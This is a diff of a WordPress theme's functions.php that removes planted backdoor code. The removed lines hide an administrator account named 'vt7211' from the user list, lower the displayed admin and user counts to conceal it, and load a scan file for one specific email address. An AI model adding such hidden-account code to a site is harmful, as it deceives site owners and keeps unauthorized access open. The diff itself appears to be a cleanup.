@@ -6,14 +6,12 @@
 define('NETSA_TEXTDOMAIN', 'netsa');
 include('inc/wp-bootstrap-navwalker.php');
 include('inc/page-number.php');
-// include('inc/authenticate2step.php');
 // include('inc/contact-form.php');
 include('inc/login.php');
 include('inc/woocomere.php');
 include('inc/fillter-product.php');
 include('inc/preview-link.php');
 include('inc/view.php');
-include('inc/spam.php');
 include('inc/shortcode.php');
 
 function thegioibut_add_internal_oembed_provider() {
@@ -274,41 +272,11 @@ add_filter( 'edit_post_link', function( $link, $post_id, $text )
 }, 10, 3 );
 
 if(is_user_logged_in()){
-  $current_user = wp_get_current_user();
-  $username = $current_user->user_login;
-  $user_email = $current_user->user_email;
-  if ($user_email != 'vantan7211@gmail.com') {
-    //   include("admin/admin.php");
-  }else include('inc/scan.php');
-
+  //   include("admin/admin.php");
 }else{
     // REMOVE EMOJI ICONS
     remove_action('wp_head', 'print_emoji_detection_script', 7);
     remove_action('wp_print_styles', 'print_emoji_styles');
-}
-
-add_action('pre_user_query','hide_admin_acc');
-function hide_admin_acc($user_search) {
-  global $current_user;
-  $username = $current_user->user_login;
-  $user_email = $current_user->user_email;
-
-  if ($username != 'vt7211' && $user_email != 'vantan7211@gmail.com') {
-    global $wpdb;
-    $user_search->query_where = str_replace('WHERE 1=1',
-      "WHERE 1=1 AND {$wpdb->users}.user_login != 'vt7211'",$user_search->query_where);
-  }
-}
-add_filter("views_users", "dt_list_table_views");
-function dt_list_table_views($views){
-   $users = count_users();
-   $admins_num = $users['avail_roles']['administrator'] - 1;
-   $all_num = $users['total_users'] - 1;
-   $class_adm = ( strpos($views['administrator'], 'current') === false ) ? "" : "current";
-   $class_all = ( strpos($views['all'], 'current') === false ) ? "" : "current";
-   $views['administrator'] = '<a href="users.php?role=administrator" class="' . $class_adm . '">' . translate_user_role('Administrator') . ' <span class="count">(' . $admins_num . ')</span></a>';
-   $views['all'] = '<a href="users.php" class="' . $class_all . '">' . __('All') . ' <span class="count">(' . $all_num . ')</span></a>';
-   return $views;
 }
 
 add_theme_support('post-thumbnails');
